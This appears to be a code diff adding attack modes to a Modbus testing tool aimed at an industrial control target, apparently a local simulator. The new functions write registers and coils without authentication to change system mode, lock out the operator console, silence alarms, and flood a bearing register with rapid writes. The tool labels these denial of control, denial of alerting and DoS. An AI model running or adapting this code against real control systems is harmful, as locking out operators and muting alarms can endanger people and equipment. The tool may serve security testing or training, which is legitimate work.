@@ -43,6 +43,10 @@ void usage(const char *prog) {
         "  fuzz <iterations>              Send malformed/edge-case function code requests\n"
         "  probe-acl                      Map out an access-control gateway's write\n"
         "                                 policy by testing a range of addresses\n"
+        "  set-mode <0|1|2>              Change SYSTEM_MODE (standby/track/maint)\n"
+        "  lockout <0|1>                 Set OPERATOR_LOCKOUT coil (deny the console)\n"
+        "  silence-alarm <0|1>           Set ALARM_SILENCED coil (deny alerting)\n"
+        "  write-storm <count>           Flood the target with rapid register writes\n"
         "  (replay mode: planned, see README roadmap - not yet implemented)\n"
         "\nExample:\n"
         "  %s 127.0.0.1 15020 enumerate\n"
@@ -278,6 +282,47 @@ int mode_fuzz(modbus_t *ctx, int iterations) {
     return 0;
 }
 
+int mode_set_mode(modbus_t *ctx, int mode) {
+    const char *name = mode == 0 ? "STANDBY" : mode == 1 ? "TRACK" : mode == 2 ? "MAINTENANCE" : "?";
+    printf("[*] Writing SYSTEM_MODE (holding_reg 100) = %d (%s)\n", mode, name);
+    if (modbus_write_register(ctx, 100, static_cast<uint16_t>(mode)) == -1) {
+        fprintf(stderr, "[-] write_register failed: %s\n", modbus_strerror(errno));
+        return 1;
+    }
+    printf("[+] System mode changed with no authentication - operational disruption.\n");
+    return 0;
+}
+
+int mode_lockout(modbus_t *ctx, int on) {
+    printf("[*] Writing OPERATOR_LOCKOUT (coil 16) = %d\n", on);
+    if (modbus_write_bit(ctx, 16, on) == -1) {
+        fprintf(stderr, "[-] write_bit failed: %s\n", modbus_strerror(errno));
+        return 1;
+    }
+    printf("[+] Operator console lockout %s - denial of control.\n", on ? "engaged" : "cleared");
+    return 0;
+}
+
+int mode_silence_alarm(modbus_t *ctx, int on) {
+    printf("[*] Writing ALARM_SILENCED (coil 17) = %d\n", on);
+    if (modbus_write_bit(ctx, 17, on) == -1) {
+        fprintf(stderr, "[-] write_bit failed: %s\n", modbus_strerror(errno));
+        return 1;
+    }
+    printf("[+] Audible alarm %s - denial of alerting.\n", on ? "silenced" : "restored");
+    return 0;
+}
+
+int mode_write_storm(modbus_t *ctx, int count) {
+    printf("[*] Sending %d rapid writes to TRACK1_BEARING (holding_reg 0)...\n", count);
+    int ok = 0;
+    for (int i = 0; i < count; i++) {
+        if (modbus_write_register(ctx, 0, static_cast<uint16_t>(i & 0xffff)) != -1) ok++;
+    }
+    printf("[+] Write storm done: %d/%d accepted - high-rate manipulation / DoS.\n", ok, count);
+    return 0;
+}
+
 } // namespace
 
 int main(int argc, char **argv) {
@@ -318,6 +363,15 @@ int main(int argc, char **argv) {
     } else if (mode == "fuzz") {
         int iters = (argc >= a + 1) ? atoi(argv[a]) : 200;
         rc = mode_fuzz(ctx, iters);
+    } else if (mode == "set-mode" && argc >= a + 1) {
+        rc = mode_set_mode(ctx, atoi(argv[a]));
+    } else if (mode == "lockout" && argc >= a + 1) {
+        rc = mode_lockout(ctx, atoi(argv[a]));
+    } else if (mode == "silence-alarm" && argc >= a + 1) {
+        rc = mode_silence_alarm(ctx, atoi(argv[a]));
+    } else if (mode == "write-storm") {
+        int n = (argc >= a + 1) ? atoi(argv[a]) : 500;
+        rc = mode_write_storm(ctx, n);
     } else if (mode == "probe-acl") {
         rc = mode_probe_acl(ctx);
     } else {
